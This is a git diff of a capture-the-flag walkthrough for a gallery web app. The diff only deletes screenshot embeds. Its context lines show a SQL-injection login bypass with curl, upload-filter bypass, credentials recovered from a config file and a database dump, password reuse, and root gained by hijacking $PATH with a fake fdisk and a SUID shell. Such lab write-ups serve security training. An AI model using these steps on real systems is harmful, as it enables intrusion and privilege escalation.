@@ -11,9 +11,6 @@ Two open TCP ports:
 
 The site is a simple image gallery with a login page (`/login.php`).
 
-![[Pasted image 20260926004713.png]]
-![[Pasted image 20260926010011.png]]
-
 ## 2. Foothold
 
 ### 2.1 SQL injection login bypass
@@ -30,14 +27,10 @@ curl -s -c cookies.txt -L \
 # -> redirected to /upload.php
 ```
 
-![[Pasted image 20260926012209.png]]
-
 ### 2.2 Upload restrictions
 
 The upload page only accepts image files. Anything other than
 `jpg`, `jpeg`, or `png` is rejected.
-
-![[Pasted image 20260926012242.png]]
 
 There are two checks in place:
 1. **Extension check** — filename must contain an allowed image extension.
@@ -113,8 +106,6 @@ The `timed out` on the connect-back (vs. instant refusal locally) confirms the
 target's **outbound traffic to the VPN subnet is firewalled**. Reverse shells
 are impossible on this box — we must use an *inbound* channel instead.
 
-![[Pasted image 20260926151028.png]]
-
 ## 4. Getting an interactive shell
 
 ### 4.1 Recover credentials from the database
@@ -132,8 +123,6 @@ private static $dbUsername     = 'theseus';
 private static $dbUserPassword = 'iamkingtheseus';
 ```
 
-![[Pasted image 20260926144643.png]]
-
 Only `mysqldump` is present (no `mysql` client), so dump the DB with it:
 
 ```bash
@@ -146,8 +135,6 @@ The `login` table contains the web admin password in plaintext:
 ```
 INSERT INTO `login` VALUES (1,'admin','Th3s3usW4sK1ng');
 ```
-
-![[Pasted image 20260926144916.png]]
 
 ### 4.2 Password reuse -> theseus system user
 
@@ -235,13 +222,9 @@ Running `strings` on the binary reveals it invokes system utilities by
 **bare name** (e.g. `cat`, `lshw`, `fdisk`, `lsblk`, `free`) instead of using
 absolute paths like `/usr/bin/cat`.
 
-![[Pasted image 20260926175640.png]]
-
 Because the commands are called without a full path, the binary resolves them
 using the `$PATH` environment variable — searching each directory in order
 until it finds a match.
-
-![[Pasted image 20260926180312.png]]
 
 ### 6.3 Hijack $PATH
 
@@ -264,8 +247,6 @@ chmod +x /tmp/fdisk
 export PATH=/tmp:$PATH
 ```
 
-![[Pasted image 20260926180421.png]]
-
 ### 6.4 Trigger and get root
 
 ```bash
@@ -273,9 +254,6 @@ export PATH=/tmp:$PATH
 /tmp/rootbash -p      # -p preserves euid=0
 id                    # euid=0(root)
 ```
-
-![[Pasted image 20260926180750.png]]
-![[Pasted image 20260926180906.png]]
 
 We are root.
 
